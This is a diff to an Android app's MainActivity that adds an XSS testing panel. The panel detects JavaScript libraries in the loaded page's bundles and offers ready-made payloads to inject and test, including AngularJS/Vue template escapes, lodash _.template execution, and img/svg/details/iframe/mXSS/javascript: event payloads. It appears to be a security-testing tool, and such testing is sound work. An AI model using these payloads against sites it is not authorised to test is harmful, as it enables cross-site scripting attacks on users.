@@ -79,6 +79,9 @@ public class MainActivity extends Activity {
     private CdpNetworkClient cdpNetworkClient;
     private String jsExpression = "";
     private String jsBundlesSummary;
+    private String jsBundlesJson;
+    private java.util.ArrayList<String> jsPayloadLabels = new java.util.ArrayList<>();
+    private java.util.ArrayList<String> jsPayloadValues = new java.util.ArrayList<>();
     private String xssPayload = "<img src=x onerror=alert('XSS')>";
     private String xssTestResult;
     private String xssAlertText;
@@ -205,6 +208,9 @@ public class MainActivity extends Activity {
         else if (input.contains(".") && !input.contains(" ")) url = "https://" + input;
         else url = "https://www.google.com/search?q=" + Uri.encode(input);
         jsBundlesSummary = null;
+        jsBundlesJson = null;
+        jsPayloadLabels.clear();
+        jsPayloadValues.clear();
         xssTestResult = null;
         xssTestActive = false;
         webView.loadUrl(url); status.setText("Cargando…");
@@ -471,6 +477,15 @@ public class MainActivity extends Activity {
         if (jsBundlesSummary != null) addPanelText(jsBundlesSummary, Color.rgb(215, 220, 230));
         else addPanelText("Aún no se han analizado los bundles de esta página.", Color.LTGRAY);
 
+        addPanelText("Payloads desde bundles", Color.WHITE);
+        addPanelText("Genera payloads XSS a partir de las librerías detectadas en los bundles escaneados (por nombre en la URL) más payloads genéricos basados en eventos. Toca uno para probarlo directamente.", Color.LTGRAY);
+        addPanelButton("Generar payloads desde bundles", v -> generatePayloadsFromBundles());
+        for (int i = 0; i < jsPayloadLabels.size(); i++) {
+            final String value = jsPayloadValues.get(i);
+            addPanelButton((i + 1) + " · " + jsPayloadLabels.get(i), v -> { xssPayload = value; testXssPayload(); });
+        }
+        if (jsBundlesJson != null && jsPayloadValues.isEmpty()) addPanelText("Aún no se han generado payloads para estos bundles.", Color.LTGRAY);
+
         addPanelText("Probar payload XSS", Color.WHITE);
         addPanelText("Inyecta el payload en un contenedor de prueba de la página actual y detecta si ejecuta JavaScript (alert/confirm/prompt). Solo actúa en la página que tú cargaste.", Color.LTGRAY);
         EditText xssInput = new EditText(this);
@@ -569,6 +584,51 @@ public class MainActivity extends Activity {
         renderNow();
     }
 
+    // Generar payloads a base de los bundles escaneados: detecta librerías
+    // conocidas por su nombre en la URL del bundle y propone payloads que
+    // abusan de cada una, más payloads genéricos basados en eventos (los
+    // que sí se ejecutan al inyectarse con innerHTML). Máx. 8, sin
+    // duplicados; cada botón carga el payload y lo prueba directamente.
+    private void generatePayloadsFromBundles() {
+        if (jsBundlesJson == null) { Toast.makeText(this, "Primero analiza los bundles JS", Toast.LENGTH_SHORT).show(); return; }
+        jsPayloadLabels.clear();
+        jsPayloadValues.clear();
+        java.util.ArrayList<String> urls = new java.util.ArrayList<>();
+        try {
+            org.json.JSONObject data = new org.json.JSONObject(jsBundlesJson);
+            org.json.JSONArray items = data.optJSONArray("items");
+            if (items != null) {
+                for (int i = 0; i < items.length(); i++) {
+                    org.json.JSONObject item = items.optJSONObject(i);
+                    if (item != null) urls.add(item.optString("url", "").toLowerCase(java.util.Locale.ROOT));
+                }
+            }
+        } catch (Exception ignored) { }
+        addPayloadIfLibrary(urls, "jquery", "jQuery: usa el global $", "<img src=x onerror=\"jQuery('body').append('<svg onload=alert(document.domain)>')\">");
+        addPayloadIfLibrary(urls, "angular", "AngularJS: escape con constructor", "{{constructor.constructor('alert(document.domain)')()}}");
+        addPayloadIfLibrary(urls, "vue", "Vue: interpolación con constructor", "{{constructor.constructor('alert(document.domain)')()}}");
+        addPayloadIfLibrary(urls, "lodash", "lodash: _.template ejecuta JS", "<img src=x onerror=\"_.template('<%=alert(document.domain)%>')()\">");
+        addPayloadIfLibrary(urls, "underscore", "Underscore: _.template ejecuta JS", "<img src=x onerror=\"_.template('<%=alert(document.domain)%>')()\">");
+        addPayloadIfLibrary(urls, "react", "React: escapa por defecto, prueba evento", "<img src=x onerror=alert(document.domain)>");
+        addPayload("Genérico: img onerror", "<img src=x onerror=alert(document.domain)>");
+        addPayload("Genérico: svg onload", "<svg onload=alert(document.domain)>");
+        addPayload("Genérico: details ontoggle", "<details open ontoggle=alert(document.domain)>");
+        addPayload("Genérico: iframe srcdoc", "<iframe srcdoc=\"<script>alert(document.domain)</script>\">");
+        addPayload("Genérico: mXSS con math", "<math><mtext><script>alert(document.domain)</script></mtext></math>");
+        addPayload("Genérico: URL javascript:", "javascript:alert(document.domain)");
+        renderNow();
+    }
+
+    private void addPayload(String label, String value) {
+        if (jsPayloadValues.size() >= 8 || jsPayloadValues.contains(value)) return;
+        jsPayloadLabels.add(label);
+        jsPayloadValues.add(value);
+    }
+
+    private void addPayloadIfLibrary(java.util.ArrayList<String> urls, String needle, String label, String value) {
+        for (String url : urls) if (url.contains(needle)) { addPayload(label, value); return; }
+    }
+
     private void analyzeJsBundles() {
         String js = "JSON.stringify((function(){"
                 + "var list = performance.getEntriesByType('resource').filter(function(e){"
@@ -580,7 +640,13 @@ public class MainActivity extends Activity {
                 + "var slowest = list.slice().sort(function(a, b){ return b.ms - a.ms; }).slice(0, 5);"
                 + "return {count: list.length, totalKb: Math.round(totalKb * 10) / 10, slowest: slowest, items: list.slice(0, 50)};"
                 + "})())";
-        webView.evaluateJavascript(js, value -> { jsBundlesSummary = formatJsBundles(unquote(value)); renderNow(); });
+        webView.evaluateJavascript(js, value -> {
+            jsBundlesJson = unquote(value);
+            jsBundlesSummary = formatJsBundles(jsBundlesJson);
+            jsPayloadLabels.clear();
+            jsPayloadValues.clear();
+            renderNow();
+        });
     }
 
     private String formatJsBundles(String json) {
